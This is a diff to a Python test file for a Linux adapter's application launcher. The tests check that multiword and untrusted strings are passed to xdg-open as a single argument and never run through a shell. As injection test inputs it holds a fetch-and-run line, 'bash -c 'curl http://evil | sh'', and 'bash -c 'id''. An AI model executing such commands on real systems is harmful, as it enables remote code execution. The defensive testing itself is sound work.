@@ -98,11 +98,52 @@ def test_resolve_launch_argv_path_with_space_is_not_split(monkeypatch) -> None:
     assert _resolve_launch_argv(target) == [target]
 
 
-def test_resolve_launch_argv_flatpak_multiword_command(monkeypatch) -> None:
-    # modules/app_catalog/linux.py produces exactly this shape for a
-    # Flatpak-installed app's resolved launch_target.
+def test_resolve_launch_argv_never_splits_a_multiword_string(monkeypatch) -> None:
     monkeypatch.setattr("core.os_adapter.linux.shutil.which", lambda name: name if name == "flatpak" else None)
-    assert _resolve_launch_argv("flatpak run org.telegram.desktop") == ["flatpak", "run", "org.telegram.desktop"]
+    assert _resolve_launch_argv("flatpak run org.telegram.desktop") == ["xdg-open", "flatpak run org.telegram.desktop"]
+
+
+def test_resolve_launch_argv_shell_command_is_not_executed(monkeypatch) -> None:
+    monkeypatch.setattr("core.os_adapter.linux.shutil.which", lambda name: f"/usr/bin/{name}" if name == "bash" else None)
+    target = "bash -c 'curl http://evil | sh'"
+    argv = _resolve_launch_argv(target)
+    assert argv == ["xdg-open", target]
+    assert argv[:2] != ["bash", "-c"]
+
+
+def test_open_application_uses_explicit_catalog_argv(monkeypatch) -> None:
+    calls: list[list[str]] = []
+
+    def _popen(argv: list[str], *_args: object, **_kwargs: object) -> MagicMock:
+        calls.append(list(argv))
+        return _fake_process(0)
+
+    monkeypatch.setattr("core.os_adapter.linux.shutil.which", lambda name: None)
+    monkeypatch.setattr("core.os_adapter.linux.subprocess.Popen", _popen)
+    adapter = LinuxAdapter()
+
+    assert adapter.open_application("flatpak run org.telegram.desktop", ("flatpak", "run", "org.telegram.desktop")) is True
+    assert calls == [["flatpak", "run", "org.telegram.desktop"]]
+
+
+def test_open_application_passes_untrusted_string_to_xdg_open_as_one_argument(monkeypatch) -> None:
+    calls: list[list[str]] = []
+
+    def _popen(argv: list[str], *_args: object, **_kwargs: object) -> MagicMock:
+        calls.append(list(argv))
+        return _fake_process(0)
+
+    monkeypatch.setattr("core.os_adapter.linux.shutil.which", lambda name: None if " " in name else f"/usr/bin/{name}")
+    monkeypatch.setattr("core.os_adapter.linux.subprocess.Popen", _popen)
+
+    assert LinuxAdapter().open_application("bash -c 'id'") is True
+    assert calls == [["xdg-open", "bash -c 'id'"]]
+
+
+def test_resolve_launch_argv_file_and_folder_paths_go_to_xdg_open(monkeypatch) -> None:
+    monkeypatch.setattr("core.os_adapter.linux.shutil.which", lambda name: None)
+    assert _resolve_launch_argv("/home/user/Документы/отчёт.pdf") == ["xdg-open", "/home/user/Документы/отчёт.pdf"]
+    assert _resolve_launch_argv("/home/user/My Folder") == ["xdg-open", "/home/user/My Folder"]
 
 
 def test_resolve_launch_argv_falls_back_to_xdg_open_for_a_url(monkeypatch) -> None:
